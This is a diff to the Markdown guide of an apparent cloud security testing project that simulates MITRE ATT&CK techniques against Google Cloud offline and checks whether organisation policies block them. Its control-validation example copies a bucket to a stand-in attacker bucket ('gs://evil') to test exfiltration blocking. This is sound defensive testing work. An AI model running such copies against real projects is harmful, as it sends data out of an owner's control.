@@ -1,45 +1,95 @@
-# 🎭 Simulation & Mocking Guide
+# 🎭 Simulation & Testing Guide
 
-This project features a robust **Simulation Mode** that allows you to test the framework logic, validation tests, and dashboard generation without requiring an active Google Cloud environment or incurring costs.
+Every script in this repository can run **offline** in simulation mode: no
+Google Cloud project, credentials or network access is needed. This is how
+the test suite (and CI) exercises all 104 MITRE ATT&CK IaaS techniques on
+every commit.
 
-## How it Works
-
-The simulation engine is implemented in `scripts/common.sh`. It wraps standard Google Cloud CLI tools (`gcloud`, `gsutil`) and intercepts calls when `SIMULATE_GCP=true`.
-
-### Intercepted Commands
-When in simulation mode:
-1.  **Commands are NOT executed** against GCP.
-2.  **Mock Logs** are generated and appended to `logs/audit_logs.json`.
-3.  **Exit Codes** are always `0` (Success) unless explicitly mocked otherwise.
-
-## Enabling Simulation Mode
-
-You can enable simulation mode in two ways:
-
-1.  **Environment Variable:**
-    ```bash
-    export FORCE_SIMULATE=true
-    ./orchestrate.sh
-    ```
-
-2.  **Explicit Flag in common.sh:**
-    The scripts check for the presence of certain environment variables to determine if they should run in mock mode.
-
-## Customizing Mock Logs
-
-The `generate_mock_audit_log` function in `scripts/common.sh` maps specific command patterns to realistic Cloud Audit Log method names:
+## Enabling simulation mode
 
 ```bash
-if [[ "$cmd" == *"instances create"* ]]; then method="v1.compute.instances.insert"; fi
-if [[ "$cmd" == *"iam service-accounts keys create"* ]]; then method="google.iam.admin.v1.CreateServiceAccountKey"; fi
+export FORCE_SIMULATE=true      # or SIMULATE_GCP=true
+./orchestrate.sh                # scenarios + all technique simulations
+./scripts/mappings/T1098_004_ssh_authorized_keys.sh   # or a single technique
 ```
 
-To add more realism, you can extend this logic to include more service-specific methods.
+## How it works
 
-## Testing Your Changes
-You should always run the test suite in simulation mode after adding new mapping scripts:
+`scripts/common.sh` wraps every cloud call:
+
+| Wrapper | Real mode | Simulation mode |
+|---|---|---|
+| `run_gcloud …` | `gcloud …` | `scripts/gcp_simulator.py gcloud …` |
+| `run_gsutil …` | `gsutil …` | `scripts/gcp_simulator.py gsutil …` |
+| `run_cmd <tool> …` (curl, ssh, bq, nmap, …) | the tool | simulated response, nothing leaves the machine |
+| `sim_sleep N` | `sleep N` (IAM / log propagation) | no-op |
+
+`gcp_simulator.py` is a **stateful** model of the CLIs, not a stub that
+always succeeds:
+
+* **Resources persist** for the run (`SIM_STATE_DIR`). A stopped instance
+  reports `TERMINATED`, a deleted service account disappears from `list`, an
+  uploaded object can be downloaded again, and IAM bindings show up in
+  `get-iam-policy`. Each script's *validation* phase observes what its
+  *setup* and *execution* phases did.
+* **Organization Policies are enforced.** After `org-policies set-policy`,
+  the simulator blocks what the real constraint blocks, for example
+  `iam.disableServiceAccountKeyCreation`, `compute.vmExternalIpAccess`,
+  `gcp.resourceLocations`, `compute.restrictCloudNATUsage`,
+  `compute.requireOsLogin`, `storage.publicAccessPrevention`,
+  `iam.allowedPolicyMemberDomains`, `compute.trustedImageProjects`,
+  `iam.workloadIdentityPoolProviders` and `compute.disableSerialPortAccess`.
+* **VPC Service Controls** perimeters block copies to buckets outside them.
+* **Telemetry is realistic.** Every call appends a Cloud-Audit-Log-shaped
+  event (`methodName`, principal, project, resource, status) to
+  `AUDIT_LOG_FILE`, attributed to the MITRE technique being exercised. The
+  technique is derived from the script name, for example
+  `T1078_004_cloud_accounts.sh` → `T1078.004`. `logging read` answers from
+  this log, so telemetry validation queries return what the simulation did.
+* Local-only commands (`config`, `auth list`) leave no audit trail, just
+  like the real CLI.
+
+## Writing a technique simulation
+
+1. Create `scripts/mappings/T<id>_<sub>_<slug>.sh` (executable) that starts with:
+
+   ```bash
+   #!/usr/bin/env bash
+   source "$(dirname "$0")/../common.sh"
+   # MITRE ATT&CK Mapping Script
+   # Technique: T1234.001 - Name
+   ```
+
+2. Follow the phases: prevention check (`run_gcloud org-policies describe …`),
+   detection (`query_scc_findings`, which reads the technique's SCC categories
+   from the manifest), then **setup → execution → validation → teardown**.
+3. Call cloud tools only through `run_gcloud` / `run_gsutil` / `run_cmd`, wait
+   with `sim_sleep`, and build unique names with `random_suffix` (never
+   `tr </dev/urandom | head`, which dies with SIGPIPE under `pipefail`).
+4. Add the technique to `static/mitre/gcp-coverage-manifest.json` with its
+   prevention, detection and telemetry, then run `make artifacts`.
+
+## Control validation (default vs. secure)
+
+Attack scripts assert outcomes instead of just running commands:
 
 ```bash
-export SIMULATE_GCP=true
-python3 -m unittest tests/test_mitre_mapping.py
+expect_allowed "copy bucket to attacker project" run_gsutil cp -r gs://a gs://evil   # default project
+expect_blocked "copy bucket to attacker project" run_gsutil cp -r gs://a gs://evil   # secure project
+finish_controls   # exit 1 if any control did not behave as expected
 ```
+
+Results go to `logs/control_results.json` and appear on the dashboard.
+
+## Testing
+
+```bash
+python -m pip install -r requirements-dev.txt
+make test            # pytest: 570+ tests, coverage gate, runs in parallel
+make lint            # bash -n + shellcheck
+make validate        # coverage manifest checks
+make verify-telemetry  # every simulation emits the telemetry its detection needs
+```
+
+The suite **fails if any test is skipped or marked xfail**. CI
+(`.github/workflows/tests.yml`) runs all of it on every push and pull request.
